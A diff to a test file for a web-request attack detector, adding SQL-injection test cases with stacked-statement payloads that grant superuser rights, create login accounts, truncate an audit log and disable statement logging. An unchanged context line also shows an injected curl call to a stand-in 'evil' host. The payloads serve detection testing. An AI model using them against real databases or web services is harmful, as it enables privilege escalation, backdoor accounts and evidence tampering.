@@ -2,6 +2,7 @@ import { describe, it, expect } from "vitest";
 import {
   decodeRequestTarget,
   escapeControlChars,
+  inspectRequestFields,
   webAttackSignal,
   clipField,
   MAX_FIELD,
@@ -146,6 +147,57 @@ describe("webAttackSignal", () => {
     expect(fires("/search?q=select name from users")).toEqual([]);
   });
 
+  it.each([
+    "/x?id=1';ALTER TABLE users RENAME COLUMN a TO b;--",
+    "/x?id=1;ALTER ROLE app SUPERUSER",
+    "/x?id=1) ; alter system set log_statement to 'none'",
+    "/x?id=1'];ALTER LOGIN sa ENABLE",
+    '/x?id=1";ALTER DATABASE "shop" SET TRUSTWORTHY ON',
+    "/x?id=1;CREATE EXTENSION dblink",
+    "/x?id=1';CREATE OR REPLACE FUNCTION run(text) RETURNS int",
+    "/x?id=1;create procedure p1 as select 1",
+    "/x?id=1');CREATE USER helper WITH PASSWORD 'x'",
+    "/x?id=1;CREATE LOGIN [helper] WITH PASSWORD='x'",
+    "/x?id=1;CREATE ROLE helper LOGIN",
+    "/x?id=1';TRUNCATE TABLE audit_log",
+    "/x?id=1;GRANT ALL PRIVILEGES ON DATABASE shop TO helper",
+    "/x?id=1';GRANT pg_execute_server_program TO helper",
+    "/x?id=1);REVOKE SELECT ON orders FROM app",
+    "/x?id=1'/**/;/**/ALTER/**/TABLE/**/users/**/ADD/**/c/**/int",
+  ])("sqli: a stacked statement that changes structure or accounts: %s (#4159)", (target) => {
+    expect(fires(target)).toEqual(["sqli"]);
+  });
+
+  it.each([
+    "/x?id=1';CREATE TABLE t(a int)",
+    "/x?id=1;CREATE VIEW v AS select 1",
+    "/x?id=1;CREATE INDEX i ON t(a)",
+    "/x?id=1;CREATE TEMP TABLE t(a int)",
+    "/x?q=jobs;create a resume",
+    "/x?q=1; grant applications open",
+    "/x?q=color=red;alter=1",
+    "/x?q=how to alter table users",
+  ])("sqli: ordinary text and CREATE TABLE / VIEW / INDEX stay quiet: %s (#4159)", (target) => {
+    expect(fires(target)).toEqual([]);
+  });
+
+  it("sqli: a browser string is no stacked statement (#4159)", () => {
+    const ua = "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0";
+    expect(webAttackSignal(ua, false)).toBeNull();
+  });
+
+  it("sqli: two statements are two identities, a cache-busting parameter is not one (#4159)", () => {
+    const digest = (target: string) =>
+      inspectRequestFields({ target, referer: "", ua: "" }).inspection?.digest;
+    const rename = digest("/x?id=1';ALTER TABLE users RENAME COLUMN a TO b;--&_=1");
+    expect(rename).toMatch(/^[0-9a-f]{16}$/);
+    expect(digest("/x?id=1';ALTER TABLE users RENAME COLUMN a TO b;--&_=2")).toBe(rename);
+    expect(digest("/x?id=1';ALTER TABLE users RENAME COLUMN a TO b&_=3")).toBe(
+      digest("/x?id=1';ALTER TABLE users RENAME COLUMN a TO b&_=4"),
+    );
+    expect(digest("/x?id=1';ALTER TABLE users RENAME COLUMN a TO c;--&_=1")).not.toBe(rename);
+  });
+
   it("returns the full match for identity and a bounded, escaped excerpt for display", () => {
     const long = `/x?q=;curl http://evil/${"a".repeat(200)}`;
     const r = webAttackSignal(long)!;
@@ -171,6 +223,10 @@ describe("webAttackSignal", () => {
       "union select ".repeat(MAX_FIELD / 13),
       "/**/".repeat(MAX_FIELD / 4),
       "x|id ".repeat(MAX_FIELD / 5),
+      "1;alter table ".repeat(MAX_FIELD / 14),
+      "1;grant all ".repeat(MAX_FIELD / 12),
+      `1;grant ${"a_".repeat(MAX_FIELD / 2 - 8)}`,
+      `1;${" ".repeat(MAX_FIELD - 2)}`,
       "=".repeat(MAX_FIELD),
     ];
     for (const shape of shapes) {
